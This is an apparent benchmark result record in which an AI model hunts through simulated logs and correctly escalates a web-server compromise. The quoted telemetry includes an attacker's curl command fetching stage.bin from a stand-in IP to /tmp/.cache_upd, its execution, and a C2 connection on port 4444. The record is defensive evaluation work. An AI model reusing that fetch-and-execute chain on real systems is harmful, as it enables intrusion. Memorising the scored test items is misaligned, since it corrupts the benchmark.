@@ -1,0 +1,179 @@
+{
+  "suite_version": "2026.12.v1",
+  "cache_key": "f3aac8ed1757e019",
+  "timestamp_utc": "2026-12-28T12:11:29.298639+00:00",
+  "model_id": "google-ai-studio/gemini-3.6-flash",
+  "model_slug": "gemini-3.6-flash",
+  "model_display_name": "Gemini 3.6 Flash",
+  "provider": "google-ai-studio",
+  "track": "autonomous_hunt",
+  "scenario_id": "ta0002_tp_webserver_lotl_script_exec",
+  "tactic_id": "TA0002",
+  "tactic_name": "Execution",
+  "ground_truth_label": "true_positive",
+  "status": "ok",
+  "error": null,
+  "raw_decision": {
+    "verdict": "escalated",
+    "rationale": "Confirmed remote command execution exploitation on app-web-07. At 14:04:10Z, an external IP (198.51.100.120) sent a malicious template expression payload to /api/v1/report/render (ev_ta0002_tp_001). The web worker java process spawned /bin/sh to fetch http://198.51.100.120/stage.bin via curl, writing it to /tmp/.cache_upd under www-data (ev_ta0002_tp_002, ev_ta0002_tp_003). The payload was executed as /tmp/.cache_upd --daemon (ev_ta0002_tp_004) and initiated an outbound C2 TCP connection to 198.51.100.120:4444 (ev_ta0002_tp_005).",
+    "cited_evidence_ids": [
+      "ev_ta0002_tp_001",
+      "ev_ta0002_tp_002",
+      "ev_ta0002_tp_003",
+      "ev_ta0002_tp_004",
+      "ev_ta0002_tp_005"
+    ],
+    "tactic_id": "TA0002",
+    "primary_entity": "app-web-07",
+    "confidence": 1,
+    "technique_ids": [
+      "T1059.004",
+      "T1105",
+      "T1190"
+    ],
+    "benign_analysis": "Tested the hypothesis of authorized deployment or routine patching. Operational deployment policy mandates that all deployments run via svc-deploy, with zero scheduled changes on app-web-07 and no valid shell execution use cases for www-data. Telemetry confirms the shell spawn was directly preceded by an inbound web exploit payload (POST /api/v1/report/render from external IP 198.51.100.120), followed by an unauthorized payload fetch (stage.bin saved to /tmp/.cache_upd), execution, and egress C2 connection on port 4444. This falsifies all benign operational explanations."
+  },
+  "scores": {
+    "overall": 1.0,
+    "decision_correct": true,
+    "decision_score": 1.0,
+    "false_positive": false,
+    "false_negative": false,
+    "evidence_grounding": 1.0,
+    "hallucinated_citations": 0,
+    "cited_valid_ids": [
+      "ev_ta0002_tp_001",
+      "ev_ta0002_tp_002",
+      "ev_ta0002_tp_003",
+      "ev_ta0002_tp_004",
+      "ev_ta0002_tp_005"
+    ],
+    "cited_invalid_ids": [],
+    "mitre_accuracy": 1.0,
+    "query_validity": 1.0,
+    "brier_score": 0.0,
+    "soar_safety": null,
+    "soar_violation": false,
+    "tool_calls_total": 9,
+    "notes": []
+  },
+  "usage": {
+    "prompt_tokens": 60113,
+    "completion_tokens": 1272,
+    "cached_tokens": 16897,
+    "neurons": 0.0,
+    "cost_usd": 0.01665171,
+    "api_calls": 9,
+    "latency_ms": 39152.15
+  },
+  "trace": [
+    {
+      "turn": 1,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "Starting hunt on app-web-07. Checking process execution events for device.hostname='app-web-07' between 14:00 and 14:30 UTC to verify java spawning shell/curl and execution of /tmp/.cache_upd."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Starting hunt on app-web-07. Checking process execution events for device.hostname='app-web-07' between 14:00 and 14:30 UTC to verify java spawning shell/curl and execution of /tmp/.cache_upd."
+    },
+    {
+      "turn": 2,
+      "tool_name": "run_sql",
+      "arguments": {
+        "sql": "SELECT id, timestamp, class_uid, \"actor.user.name\" as user_name, \"process.parent_process.name\" as parent_process, \"process.name\" as process_name, \"process.cmd_line\" as cmd_line, \"src_endpoint.ip\" as src_ip, \"dst_endpoint.ip\" as dst_ip, \"file.path\" as file_path\nFROM events \nWHERE \"device.hostname\" = 'app-web-07'\nORDER BY timestamp ASC"
+      },
+      "ok": true,
+      "row_count": 8,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0002_tp_002\", \"timestamp\": \"2026-12-27T14:04:12Z\", \"class_uid\": 1007, \"user_name\": \"www-data\", \"parent_process\": \"java\", \"process_name\": \"sh\", \"cmd_line\": \"/bin/sh -c curl -sS http://198.51.100.120/stage.b"
+    },
+    {
+      "turn": 3,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "Found explicit evidence of remote command execution: java -> /bin/sh -> curl fetching http://198.51.100.120/stage.bin, saving to /tmp/.cache_upd, and executing /tmp/.cache_upd --daemon. Now checking overall telemetry for any additional related events or prevalence."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Found explicit evidence of remote command execution: java -> /bin/sh -> curl fetching http://198.51.100.120/stage.bin, saving to /tmp/.cache_upd, and executing /tmp/.cache_upd --daemon. Now checking overall telemetry for any additional rela"
+    },
+    {
+      "turn": 4,
+      "tool_name": "run_sql",
+      "arguments": {
+        "sql": "SELECT id, timestamp, class_uid, \"metadata.log_source\", \"device.hostname\", \"actor.user.name\", \"user.name\", \"process.name\", \"process.cmd_line\", \"src_endpoint.ip\", \"dst_endpoint.ip\", \"http_request.url.url_string\", \"message\"\nFROM events\nWHERE \"dst_endpoint.ip\" = '198.51.100.120' \n   OR \"src_endpoint.ip\" = '198.51.100.120'\n   OR \"process.cmd_line\" LIKE '%198.51.100.120%'\n   OR \"process.cmd_line\" LIKE '%.cache_upd%'\n   OR \"file.path\" LIKE '%.cache_upd%'\nORDER BY timestamp ASC"
+      },
+      "ok": true,
+      "row_count": 5,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0002_tp_001\", \"timestamp\": \"2026-12-27T14:04:10Z\", \"class_uid\": 4002, \"metadata.log_source\": \"cloudflare_waf\", \"device.hostname\": null, \"actor.user.name\": null, \"user.name\": null, \"process.name\": null, \"pr"
+    },
+    {
+      "turn": 5,
+      "tool_name": "get_prevalence",
+      "arguments": {
+        "field": "dst_endpoint.ip",
+        "value": "198.51.100.120"
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "{\"field\": \"dst_endpoint.ip\", \"value\": \"198.51.100.120\", \"count\": 1, \"total_events\": 11, \"percentage\": 9.09, \"prevalence_pct\": 9.09, \"distinct_values\": 2, \"sample_event_ids\": [\"ev_ta0002_tp_005\"]}"
+    },
+    {
+      "turn": 6,
+      "tool_name": "get_entity_history",
+      "arguments": {
+        "entity_value": "app-web-07"
+      },
+      "ok": true,
+      "row_count": 8,
+      "output_preview": "{\"entity\": \"app-web-07\", \"event_count\": 8, \"first_seen\": \"2026-12-27T14:04:12Z\", \"last_seen\": \"2026-12-27T14:25:12Z\", \"log_sources\": [\"crowdstrike_edr\", \"linux_auditd\"], \"event_ids\": [\"ev_ta0002_tp_002\", \"ev_ta0002_tp_003\", \"ev_ta0002_tp_00"
+    },
+    {
+      "turn": 7,
+      "tool_name": "run_sql",
+      "arguments": {
+        "sql": "SELECT id, timestamp, class_uid, \"metadata.log_source\", \"device.hostname\", \"actor.user.name\", \"process.name\", message\nFROM events\nORDER BY timestamp ASC"
+      },
+      "ok": true,
+      "row_count": 11,
+      "output_preview": "{\"ok\": true, \"rows\": [{\"id\": \"ev_ta0002_tp_001\", \"timestamp\": \"2026-12-27T14:04:10Z\", \"class_uid\": 4002, \"metadata.log_source\": \"cloudflare_waf\", \"device.hostname\": null, \"actor.user.name\": null, \"process.name\": null, \"message\": \"Suspicious"
+    },
+    {
+      "turn": 8,
+      "tool_name": "note_trail",
+      "arguments": {
+        "note": "Completed full timeline analysis and benign check. Telemetry confirms remote command execution via web application vulnerability (POST /api/v1/report/render), shell command execution downloading stage.bin via curl, dropping /tmp/.cache_upd, launching it as a daemon, and establishing outbound C2 TCP connection to 198.51.100.120:4444. Submitting escalated verdict."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Completed full timeline analysis and benign check. Telemetry confirms remote command execution via web application vulnerability (POST /api/v1/report/render), shell command execution downloading stage.bin via curl, dropping /tmp/.cache_upd,"
+    },
+    {
+      "turn": 9,
+      "tool_name": "submit_hunt_verdict",
+      "arguments": {
+        "verdict": "escalated",
+        "rationale": "Confirmed remote command execution exploitation on app-web-07. At 14:04:10Z, an external IP (198.51.100.120) sent a malicious template expression payload to /api/v1/report/render (ev_ta0002_tp_001). The web worker java process spawned /bin/sh to fetch http://198.51.100.120/stage.bin via curl, writing it to /tmp/.cache_upd under www-data (ev_ta0002_tp_002, ev_ta0002_tp_003). The payload was executed as /tmp/.cache_upd --daemon (ev_ta0002_tp_004) and initiated an outbound C2 TCP connection to 198.51.100.120:4444 (ev_ta0002_tp_005).",
+        "cited_evidence_ids": [
+          "ev_ta0002_tp_001",
+          "ev_ta0002_tp_002",
+          "ev_ta0002_tp_003",
+          "ev_ta0002_tp_004",
+          "ev_ta0002_tp_005"
+        ],
+        "tactic_id": "TA0002",
+        "primary_entity": "app-web-07",
+        "confidence": 1,
+        "technique_ids": [
+          "T1059.004",
+          "T1105",
+          "T1190"
+        ],
+        "benign_analysis": "Tested the hypothesis of authorized deployment or routine patching. Operational deployment policy mandates that all deployments run via svc-deploy, with zero scheduled changes on app-web-07 and no valid shell execution use cases for www-data. Telemetry confirms the shell spawn was directly preceded by an inbound web exploit payload (POST /api/v1/report/render from external IP 198.51.100.120), followed by an unauthorized payload fetch (stage.bin saved to /tmp/.cache_upd), execution, and egress C2 connection on port 4444. This falsifies all benign operational explanations."
+      },
+      "ok": true,
+      "row_count": null,
+      "output_preview": "Terminal verdict submitted."
+    }
+  ]
+}
